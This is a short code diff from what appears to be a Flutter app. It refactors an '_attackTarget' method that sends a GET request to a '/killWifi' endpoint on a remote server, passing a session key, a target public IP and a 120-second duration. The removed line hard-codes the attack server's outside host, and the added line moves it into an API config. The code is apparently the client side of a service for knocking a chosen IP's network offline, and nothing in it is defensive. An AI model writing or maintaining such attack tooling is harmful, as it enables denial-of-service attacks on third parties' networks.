@@ -1,6 +1,7 @@
 import 'dart:convert';
 import 'package:flutter/material.dart';
 import 'package:http/http.dart' as http;
+import 'api_config.dart';
 
 class WifiInternalPage extends StatefulWidget {
   final String sessionKey;
@@ -68,7 +69,7 @@ class _WifiInternalPageState extends State<WifiInternalPage> {
   Future<void> _attackTarget() async {
     setState(() => isAttacking = true);
     final url = Uri.parse(
-        "http://hoxtenhafz.jscloud.my.id:2004/killWifi?key=${widget.sessionKey}&target=$publicIp&duration=120");
+        ApiConfig.get("/killWifi?key=${widget.sessionKey}&target=$publicIp&duration=120"));
     try {
       final res = await http.get(url);
       if (res.statusCode == 200) {
